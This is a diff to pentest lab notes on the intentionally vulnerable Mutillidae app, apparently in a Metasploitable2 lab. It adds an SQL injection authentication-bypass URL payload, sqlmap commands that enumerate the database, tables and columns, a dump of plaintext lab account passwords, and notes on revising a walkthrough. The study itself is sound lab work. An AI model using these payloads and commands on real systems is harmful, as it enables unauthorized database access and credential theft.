@@ -440,6 +440,89 @@ Command conventions, placeholders and output file naming are in [🧭 phase-walk
 - **Target:** `Cookie injection`
 - **Impact:** `Blog entry is saved under the admin profile`
 
+#### `WSTG-INPV-05` · `SQLi - Authentication bypass`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** `http://meta2/mutillidae/index.php?page=user-info.php&username=%27+or+1%3D1--+-&password=&user-info-php-submit-button=View+Account+Details`
+- **Type and technique:** `string SQLi`
+- **Evidence:** `at passwords part`
+- **Impact:** `all passwords leaked`
+
+#### `WSTG-INPV-05` · `Login - Boolean-based, error based and union based`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** `POST /mutillidae/index.php?page=login.php HTTP/1.1`
+- **Type and technique:** `boolean based, error based and union based`
+- **Evidence:** `sqlmap -r login-request.txt --batch --technique=BEUSQ --risk=1 --threads=2 --level=1 --proxy=http://127.0.0.1:8080`
+
+#### `WSTG-INPV-05` · `SQLi - DB info leaked`
+
+- **Related questions:** `Qxx`
+- **URL / parameter:** 
+    - Current db: `sqlmap -r login-request.txt --current-db --batch --technique=BEUSQ --risk=1 --threads=2 --level=1 --proxy=http://127.0.0.1:8080`
+    - Tables: `sqlmap -r login-request.txt --batch --technique=BEUSQ -D owasp10 --tables --risk=1 --threads=2 --level=1 -p password --proxy=http://127.0.0.1:8080`
+    - Columns: `sqlmap -r login-request.txt --batch --technique=BEUSQ -D owasp10 -T accounts --columns --risk=1 --threads=2 --level=1 -p password --proxy=http://127.0.0.1:8080`
+- **Type and technique:** `sqlmap`
+- **Flag / value:**
+    - DB: `owasp-10`
+    - Tables: 
+    ```
+    +----------------+
+    | accounts       |
+    | blogs_table    |
+    | captured_data  |
+    | credit_cards   |
+    | hitlog         |
+    | pen_test_tools |
+    +----------------+
+    ```
+    - Columns: 
+        - Accounts: 
+    ```
+    +-------------+------------+
+    | Column      | Type       |
+    +-------------+------------+
+    | cid         | int(11)    |
+    | is_admin    | varchar(5) |
+    | mysignature | text       |
+    | password    | text       |
+    | username    | text       |
+    +-------------+------------+
+    ```
+    - Dump:
+    ```
+    +-----+----------+--------------+-----------+-----------------------------+
+    | cid | is_admin | password     | username  | mysignature                 |
+    +-----+----------+--------------+-----------+-----------------------------+
+    | 1   | TRUE     | adminpass    | admin     | Monkey!                     |
+    | 2   | TRUE     | somepassword | adrian    | Zombie Films Rock!          |
+    | 3   | FALSE    | monkey       | john      | I like the smell of confunk |
+    | 4   | FALSE    | password     | jeremy    | d1373 1337 speak            |
+    | 5   | FALSE    | password     | bryce     | I Love SANS                 |
+    | 6   | FALSE    | samurai      | samurai   | Carving Fools               |
+    | 7   | FALSE    | password     | jim       | Jim Rome is Burning         |
+    | 8   | FALSE    | password     | bobby     | Hank is my dad              |
+    | 9   | FALSE    | password     | simba     | I am a cat                  |
+    | 10  | FALSE    | password     | dreveil   | Preparation H               |
+    | 11  | FALSE    | password     | scotty    | Scotty Do                   |
+    | 12  | FALSE    | password     | cal       | Go Wildcats                 |
+    | 13  | FALSE    | password     | john      | Do the Duggie!              |
+    | 14  | FALSE    | 42           | kevin     | Doug Adams rocks            |
+    | 15  | FALSE    | set          | dave      | Bet on S.E.T. FTW           |
+    | 16  | FALSE    | pentest      | ed        | Commandline KungFu anyone?  |
+    | 17  | NULL     | das          | das       | das                         |
+    | 18  | NULL     | das          | das       | das                         |
+    | 19  | NULL     | das          | das       | das                         |
+    | 20  | NULL     | das          | 1         | das                         |
+    | 21  | NULL     | das          | 1 AND 1=1 | das                         |
+    | 22  | NULL     | das          | 0         | das                         |
+    | 23  | NULL     | 1            | das       | das                         |
+    | 24  | NULL     | 0            | das       | das                         |
+    | 25  | NULL     | 1 AND 1=1    | das       | das                         |
+    +-----+----------+--------------+-----------+-----------------------------+
+
+    ```
+
 #### `<WSTG-ID>` · `<Finding title>`
 
 - **Related questions:** `Qxx`
@@ -482,6 +565,12 @@ Command conventions, placeholders and output file naming are in [🧭 phase-walk
     - What would need to change in block b: instead of crafting curl commands, just list the actions and the probes you need to send. Maintain, nonetheless, the rest of guidance descriptions (what to do with the reuslt, next steps, etc, etc)
     - There's another block d, naming the engine, which is easy to identify just by looking instead of crafting, executing and analyzing manual commands. The walkthrough is definitely not time efficient.
     - The links and relations between blocks is not clear at all. It's messy. That part needs attention and refactoring: build a strong methodology of steps (now is scattered all around the guide) that is clear, concise and straight to the point
+- Remove introductory parts. Reduce noise on initial explanations. Maintain just the core, global knowledge about the steps you need to perform. Everything else is noise
+- **Again**: block d, step 2. No need for curls, you can do that directly on the browser. Therefore, the phase should be just listing the 2 techniques you need to perform, order by and union. End.
+- **Filtering in sqlmap by parameter matters**
+    - That filtering with parameter is covered in further sqlmap steps in the guide. Maintain and extend with current db, tables and columns switches
+
+
 ***
 
 ## 🔑 CREDENTIALS TRACKER (all targets)
@@ -498,6 +587,72 @@ Command conventions, placeholders and output file naming are in [🧭 phase-walk
 | `ed` | `pentest, phrase=Commandline KungFu anyone?` | `/passwords/accounts.txt` | `http://meta2/mutillidae/passwords/accounts.txt` | `user` 
 | `dbHost=localhost,dbUser=root,dbName=owasp10` | `root` | `mutillidae/config.inc` | `http://meta2/mutillidae/config.inc` | `admin` |
 | `<user>` | `<secret>` | `<source>` | `<url or service>` | `<access level>` |
+
+```
+Username=admin
+Password=adminpass
+Signature=Monkey!
+
+Username=adrian
+Password=somepassword
+Signature=Zombie Films Rock!
+
+Username=john
+Password=monkey
+Signature=I like the smell of confunk
+
+Username=jeremy
+Password=password
+Signature=d1373 1337 speak
+
+Username=bryce
+Password=password
+Signature=I Love SANS
+
+Username=samurai
+Password=samurai
+Signature=Carving Fools
+
+Username=jim
+Password=password
+Signature=Jim Rome is Burning
+
+Username=bobby
+Password=password
+Signature=Hank is my dad
+
+Username=simba
+Password=password
+Signature=I am a cat
+
+Username=dreveil
+Password=password
+Signature=Preparation H
+
+Username=scotty
+Password=password
+Signature=Scotty Do
+
+Username=cal
+Password=password
+Signature=Go Wildcats
+
+Username=john
+Password=password
+Signature=Do the Duggie!
+
+Username=kevin
+Password=42
+Signature=Doug Adams rocks
+
+Username=dave
+Password=set
+Signature=Bet on S.E.T. FTW
+
+Username=ed
+Password=pentest
+Signature=Commandline KungFu anyone?
+```
 
 ***
 
